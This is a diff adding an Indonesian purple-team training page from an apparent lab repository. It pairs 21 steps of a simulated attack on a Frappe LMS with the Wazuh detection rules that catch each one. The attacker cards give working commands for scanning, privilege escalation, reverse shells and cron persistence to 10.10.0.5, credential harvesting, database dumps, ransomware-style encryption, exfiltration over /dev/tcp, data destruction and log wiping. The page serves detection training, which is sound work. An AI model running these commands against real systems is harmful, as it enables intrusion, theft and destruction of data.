@@ -1,0 +1,323 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Panduan 03: Sudut Pandang Total (Attacker vs SOC Per Langkah)</title>
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<div class="layout">
+  <aside>
+    <a class="brand" href="index.html"><span class="dot"></span> SKYLEARN-INCIDENT</a>
+    <nav>
+      <a href="index.html"><span class="n">00</span> Overview &amp; Arsitektur</a>
+      <div class="nav-sep">Sudut Pandang</div>
+      <a href="01-attacker.html"><span class="n">01</span> Penyerang (Red Team)</a>
+      <a href="02-soc.html"><span class="n">02</span> SOC / Blue Team</a>
+      <a href="03-total.html" class="active"><span class="n">03</span> Total (Per Langkah)</a>
+    </nav>
+    <div class="side-note">
+      Repo: <strong>github.com/iifianxx/skylearn-incident-demo</strong><br><br>
+      Ikuti panduan ini langkah demi langkah. Progres centang tersimpan otomatis di browser.
+    </div>
+  </aside>
+
+  <main>
+    <div class="progress">
+      <span>Purple View</span>
+      <div class="bar"><i id="barFill"></i></div>
+      <span id="barText">0 / 0</span>
+    </div>
+
+    <header class="hero">
+      <div class="kicker amber">Panduan 03 &middot; Sudut Pandang Total (Purple Team Per Langkah)</div>
+      <h1>Aksi Penyerang vs Deteksi SOC &mdash; Pemetaan 21 Langkah</h1>
+      <p>Setiap aksi penyerang disandingkan langsung 1-lawan-1 dengan Rule Wazuh SIEM dan jalur telemetri yang mendeteksinya. Untuk langkah operasional forensik, patching, dan recovery secara lengkap, buka <a href="02-soc.html"><strong>02 &middot; SOC / Blue Team</strong></a>.</p>
+    </header>
+    <section id="mapping">
+      <div class="sec-head"><span class="sec-num">01</span><h2>Pemetaan Berdampingan Langkah 01&ndash;21</h2></div>
+      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 01 &middot; ATTACKER (1 (Recon))</div>
+          <h3>Port Scanning (Nmap)</h3>
+          <p><strong>Tujuan:</strong> Memindai port terbuka dan versi layanan pada server target LMS</p>
+          <p><strong>Command/Payload:</strong> <code>nmap -sV -sC 192.168.43.159</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 01 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100109</span> (100100, 100101, 100109)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+          <p>Relasi Parent–Child: Parent Rule menangkap seluruh trafik HTTP/WAF umum, sedangkan Child Rule (100109) menyaring probe HTTP dari Nmap (-sV / -sC) yang membawa User-Agent Nmap Scripting Engine maupun path uji /nmaplowercheck.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 02 &middot; ATTACKER (1 (Recon))</div>
+          <h3>Technology Fingerprinting (WhatWeb)</h3>
+          <p><strong>Tujuan:</strong> Mengidentifikasi teknologi web server, framework, dan header aplikasi</p>
+          <p><strong>Command/Payload:</strong> <code>whatweb -v http://192.168.43.159</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 02 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100103</span> (100103)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+          <p>Relasi Parent–Child: Parent Rule menangkap seluruh trafik HTTP/WAF umum, sedangkan Child Rule (100103) menyaring permintaan yang membawa identitas WhatWeb/&lt;versi&gt; pada header User-Agent.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 03 &middot; ATTACKER (1 (Recon))</div>
+          <h3>Web Vulnerability Scanning (Nikto)</h3>
+          <p><strong>Tujuan:</strong> Memindai kerentanan web, misconfig, dan file sensitif pada server</p>
+          <p><strong>Command/Payload:</strong> <code>nikto -h http://192.168.43.159</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 03 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100104</span> (100104)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+          <p>Relasi Parent–Child: Menurunkan Parent Rule bawaan Wazuh 31104 (common web attack) dan WAF 100011 agar ribuan probe kerentanan dari Nikto diklasifikasikan secara spesifik ke Child Rule 100104.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 04 &middot; ATTACKER (1 (Recon))</div>
+          <h3>Directory Brute-Force (Gobuster)</h3>
+          <p><strong>Tujuan:</strong> Menemukan direktori dan path tersembunyi pada web LMS</p>
+          <p><strong>Command/Payload:</strong> <code>gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 04 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100105</span> (100105)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log (31151), WAF ModSecurity (waf-audit.log)</code></p>
+          <p>Relasi Parent–Child: Selain memeriksa User-Agent (gobuster/3.8.2) dari log Nginx/WAF, rule ini menjadikan 31151 sebagai Parent Rule agar lonjakan ratusan error 404 dari wordlist tetap tertangkap sebagai directory brute-force.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 05 &middot; ATTACKER (1 (Recon))</div>
+          <h3>API Endpoint Enumeration (ffuf)</h3>
+          <p><strong>Tujuan:</strong> Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses</p>
+          <p><strong>Command/Payload:</strong> <code>ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 05 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100106</span> (100106, 100108, 100116)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+          <p>Relasi Parent–Child: Child Rule menyaring trafik HTTP/WAF dari aktivitas fuzzing endpoint /api/method/lms.lms.api.FUZZ yang mengirimkan User-Agent bawaan Fuzz Faster U Fool v2.1.0-dev.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 06 &middot; ATTACKER (1 (Recon))</div>
+          <h3>Information Disclosure (Kebocoran Endpoint API LMS)</h3>
+          <p><strong>Tujuan:</strong> Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200)</p>
+          <p><strong>Command/Payload:</strong> <code>curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 06 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100107</span> (100107)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log (nginx-access.log)</code></p>
+          <p>Relasi Parent–Child: Permintaan HTTP biasa yang di-decode oleh Parent Rule Nginx dinaikkan menjadi alert Level 10 oleh Child Rule karena menyasar endpoint sensitif tanpa autentikasi.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 07 &middot; ATTACKER (3 (Delivery))</div>
+          <h3>Initial Access - Login Akun Mahasiswa (Kredensial Bocor)</h3>
+          <p><strong>Tujuan:</strong> Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1</p>
+          <p><strong>Command/Payload:</strong> <code>POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 07 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100202</span> (100201, 100202)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log (nginx-access.log)</code></p>
+          <p>Relasi Parent–Child: Login berhasil biasa (100201) hanya bernilai Level 5 karena juga dilakukan pengguna normal, namun ketika berkorelasi dengan akses get_lms_settings sebelumnya dari IP yang sama, Child Rule 100202 langsung mengangkatnya menjadi Level 12 (Attack Chain Fase 1 ke Fase 3).</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 08 &middot; ATTACKER (4A (BAC))</div>
+          <h3>Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)</h3>
+          <p><strong>Tujuan:</strong> Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285)</p>
+          <p><strong>Command/Payload:</strong> <code>fetch(&quot;http://192.168.43.159/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 08 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100301</span> (100300, 100301)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>WAF ModSecurity (10701 / 10702)</code></p>
+          <p>Relasi Parent–Child: Log akses Nginx biasa tidak menyimpan isi body JSON POST, sehingga deteksi diturunkan dari Parent Rule WAF ModSecurity (100011 — Level 0) yang memeriksa payload permintaan.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 09 &middot; ATTACKER (4B (SSTI))</div>
+          <h3>Server-Side Template Injection / SSTI (Jinja2)</h3>
+          <p><strong>Tujuan:</strong> Mengeksekusi kode Python arbitrer di server melalui template Jinja2 tanpa sanitasi (CVE-2019-8341)</p>
+          <p><strong>Command/Payload:</strong> <code>Payload {{7*7}} &amp; {% set x=self._TemplateReference__context...Popen(...) %} di Laporan Akademik (Generate PDF)</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 09 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100401</span> (100401, 100403)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Nginx Access Log, WAF ModSecurity (934180 / 934200 / 10710)</code></p>
+          <p>Relasi Parent–Child: Menggabungkan Parent Rule Nginx (untuk payload di URL/query) dan WAF ModSecurity (untuk payload di dalam body JSON POST).</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 10 &middot; ATTACKER (4B (RCE))</div>
+          <h3>Reverse Shell &amp; Remote Code Execution (RCE)</h3>
+          <p><strong>Tujuan:</strong> Membuka sesi shell interaktif dari container LMS ke mesin penyerang (Kali)</p>
+          <p><strong>Command/Payload:</strong> <code>bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 10 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100402</span> (100402)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd (teks &amp; HEX), Bash Trap, Firewall Egress (LMS-EGRESS), Suricata (eve.json)</code></p>
+          <p>Relasi Parent–Child: Child Rule menyatukan empat lapis telemetri (kernel, shell container, firewall host, dan IDS jaringan) serta menerjemahkan argumen HEX dari Parent Rule Auditd.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 11 &middot; ATTACKER (5 (Install))</div>
+          <h3>Post-Exploitation System Enumeration (Internal Recon)</h3>
+          <p><strong>Tujuan:</strong> Mengetahui identitas user, hak akses, hostname, dan lingkungan container target</p>
+          <p><strong>Command/Payload:</strong> <code>whoami; id; hostname; uname -a</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 11 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100501</span> (100501)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap (lms-bashtrap)</code></p>
+          <p>Relasi Parent–Child: Parent Rule (100012–100015) menangkap seluruh log eksekusi perintah mentah (Level 0), sedangkan Child Rule (100501) menyaring perintah berpola enumerasi pasca-eksploitasi menjadi alert Level 9.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 12 &middot; ATTACKER (5 (Install))</div>
+          <h3>Credential Harvesting (Pembacaan site_config.json)</h3>
+          <p><strong>Tujuan:</strong> Mencuri kredensial MariaDB, PostgreSQL, dan secret key dalam bentuk plaintext (CWE-312)</p>
+          <p><strong>Command/Payload:</strong> <code>cat ~/frappe-bench/sites/lms.localhost/site_config.json</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 12 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100502</span> (100502)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd (teks, HEX, lms_cred), Bash Trap, Wazuh FIM (Syscheck)</code></p>
+          <p>Relasi Parent–Child: Mengorelasikan pembacaan perintah (Bash Trap), akses syscall file (Auditd), dan modifikasi integritas file (FIM 550) ke dalam satu Child Rule.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 13 &middot; ATTACKER (5 (Install))</div>
+          <h3>Persistence via Crontab</h3>
+          <p><strong>Tujuan:</strong> Mempertahankan akses reverse shell secara otomatis setiap menit jika koneksi terputus</p>
+          <p><strong>Command/Payload:</strong> <code>echo &quot;* * * * * bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1&quot; | crontab -</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 13 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100503</span> (100503)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd (lms_cron), Bash Trap, Wazuh FIM (Syscheck)</code></p>
+          <p>Relasi Parent–Child: Baik perintah pemasangan crontab - di shell maupun penambahan file jadwal baru yang ditangkap Parent Rule FIM (554) langsung dinaikkan menjadi alert Level 13.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 14 &middot; ATTACKER (6 (Lateral))</div>
+          <h3>MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth)</h3>
+          <p><strong>Tujuan:</strong> Mengenumerasi tabel internal Frappe serta mengambil data akun dan hash password user</p>
+          <p><strong>Command/Payload:</strong> <code>mysql -h mariadb -u _52200cc50a88a5e9 -pLpjhd1ntrNjRN28e _52200cc50a88a5e9 -e &quot;SHOW TABLES; SELECT name, email FROM tabUser; SELECT * FROM __Auth;&quot;</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 14 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100601</span> (100601)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap, MariaDB Audit (server_audit.log)</code></p>
+          <p>Relasi Parent–Child: Kueri operasional Frappe sehari-hari pada Parent Rule 100017 tetap berada di Level 0 (karena menggunakan klausa WHERE), sedangkan kueri dump massal pada tabel akun (tabUser) dan hash password (__Auth) diangkat oleh Child Rule ke Level 12.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 15 &middot; ATTACKER (6 (Lateral))</div>
+          <h3>Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3)</h3>
+          <p><strong>Tujuan:</strong> Berpindah ke server database akademik (10.10.0.3) dan mendump 5.000 data mahasiswa &amp; 30.000 nilai (CWE-284)</p>
+          <p><strong>Command/Payload:</strong> <code>PGPASSWORD=&#x27;SkyL3arn@ppP4ss&#x27; psql -h 10.10.0.3 -U skylearn_app -d skylearn_corp -c &quot;\dt&quot; &amp;&amp; pg_dump -h 10.10.0.3 -U skylearn_app skylearn_corp &gt; /tmp/loot_skylearn_full.sql</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 15 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100602</span> (100602)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap, PostgreSQL (pglog), Suricata (eve.json)</code></p>
+          <p>Relasi Parent–Child: Memadukan telemetri host asal (lms-vm), jaringan antar-VM (Suricata), dan server tujuan (db-vm 10.10.0.3 via Parent Rule 100016).</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 16 &middot; ATTACKER (7 (Impact))</div>
+          <h3>Data Staging &amp; Archiving di /tmp</h3>
+          <p><strong>Tujuan:</strong> Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi &amp; dieksfiltrasi</p>
+          <p><strong>Command/Payload:</strong> <code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 16 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100701</span> (100701)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap, Wazuh FIM (/tmp)</code></p>
+          <p>Relasi Parent–Child: Baik perintah kompilasi arsip di shell maupun kemunculan fisik berkas hasil dump pada Parent Rule FIM (554) dikorelasikan oleh Child Rule sebagai aktivitas pengumpulan data (Data Staging) sebelum eksfiltrasi.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 17 &middot; ATTACKER (7 (Impact))</div>
+          <h3>Simulasi Ransomware - Enkripsi Data (OpenSSL AES-256)</h3>
+          <p><strong>Tujuan:</strong> Mengenkripsi arsip data hasil curian sebagai bagian dari simulasi ransomware</p>
+          <p><strong>Command/Payload:</strong> <code>openssl enc -aes-256-cbc -salt -pbkdf2 -in /tmp/loot_all.tar.gz -out /tmp/loot_encrypted.bin -pass pass:Str0ngP@ssw0rd2026</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 17 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100702</span> (100702)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd (teks &amp; HEX), Bash Trap</code></p>
+          <p>Relasi Parent–Child: Dari seluruh perintah yang ditangkap Parent Rule pada service account frappe, pemanggilan enkripsi file simetris langsung dinaikkan oleh Child Rule ke Level 15 karena bukan perilaku normal layanan web dan menandakan fase Impact ransomware.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 18 &middot; ATTACKER (7 (Exfil))</div>
+          <h3>Data Exfiltration (Eksfiltrasi Data Terenkripsi)</h3>
+          <p><strong>Tujuan:</strong> Mengirimkan file hasil dump terenkripsi keluar dari container LMS ke mesin penyerang</p>
+          <p><strong>Command/Payload:</strong> <code>cat /tmp/loot_encrypted.bin &gt; /dev/tcp/10.10.0.5/5555</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 18 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100703</span> (100703)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap, Firewall Egress (DPT=5555), Suricata (eve.json)</code></p>
+          <p>Relasi Parent–Child: Child Rule menutup celah eksfiltrasi living-off-the-land (tanpa tool tambahan seperti curl/scp) dengan menggabungkan bukti pembacaan file di host dan bukti aliran data keluar port 5555 di firewall serta Suricata.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 19 &middot; ATTACKER (7 (Impact))</div>
+          <h3>Database Destruction (TRUNCATE PostgreSQL &amp; DELETE MariaDB)</h3>
+          <p><strong>Tujuan:</strong> Menghapus seluruh data akademik di PostgreSQL dan seluruh akun user LMS di MariaDB</p>
+          <p><strong>Command/Payload:</strong> <code>TRUNCATE mahasiswa, nilai_akademik, dosen CASCADE; / DELETE FROM tabUser WHERE name != &#x27;Administrator&#x27;;</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 19 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100704</span> (100704)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap, PostgreSQL (pglog), MariaDB Audit (server_audit.log)</code></p>
+          <p>Relasi Parent–Child: Dipisahkan secara tegas dari rule dump database (100601 &amp; 100602) sehingga satu perintah penghapusan data akademik maupun akun pengguna langsung terklasifikasi sebagai Data Destruction (Level 15) tanpa memicu alert ganda.</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 20 &middot; ATTACKER (7 (Impact))</div>
+          <h3>Pembuatan Ransom Note (RANSOM_NOTE.txt)</h3>
+          <p><strong>Tujuan:</strong> Meninggalkan pesan tebusan ransomware di server target</p>
+          <p><strong>Command/Payload:</strong> <code>cat &gt; /tmp/RANSOM_NOTE.txt &lt;&lt;&#x27;EOF&#x27; ... YOUR DATA HAS BEEN ENCRYPTED ... EOF</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 20 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100705</span> (100705)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd, Bash Trap, Wazuh FIM (Syscheck)</code></p>
+          <p>Relasi Parent–Child: Mendeteksi penjatuhan catatan tebusan dari dua sisi sekaligus — saat perintah penulisan dijalankan di shell (Parent Rule Auditd/Bash Trap) dan saat berkas fisiknya muncul atau berubah di sistem file (Parent Rule FIM 554/550).</p>
+        </div>
+      </div>      <div class="cards">
+        <div class="card">
+          <div class="card-num">STEP 21 &middot; ATTACKER (7 (Evasion))</div>
+          <h3>Anti-Forensics / Cover Tracks (Hapus Jejak &amp; Log)</h3>
+          <p><strong>Tujuan:</strong> Menghapus riwayat perintah shell, mengosongkan log aplikasi, menghapus file sementara, dan mencabut cron</p>
+          <p><strong>Command/Payload:</strong> <code>history -c; export HISTFILE=/dev/null; &gt; ~/frappe-bench/logs/worker.log; rm -f /tmp/loot_*; crontab -r</code></p>
+        </div>
+        <div class="card">
+          <div class="card-num">STEP 21 &middot; SOC / WAZUH DETECTION</div>
+          <h3>Rule <span class="tag">100706</span> (100706)</h3>
+          <p><strong>Jalur Telemetri:</strong> <code>Auditd (lms_logs &amp; rm), Bash Trap</code></p>
+          <p>Relasi Parent–Child: Meskipun penyerang menghapus artefak lokal dan mematikan trap di tahap akhir, perintah penghapusan tersebut sudah lebih dulu ditangkap Parent Rule dan dikirim real-time ke Wazuh Manager sehingga terekam sebagai bukti anti-forensics pada Child Rule 100706.</p>
+        </div>
+      </div>
+    </section>
+    <div class="pager">
+      <a href="02-soc.html">&larr; 02 &middot; Sudut Pandang SOC / Blue Team</a>
+      <a href="index.html">Kembali ke Overview (00) &rarr;</a>
+    </div>
+  </main>
+</div>
+<script src="assets/app.js"></script>
+</body>
+</html>
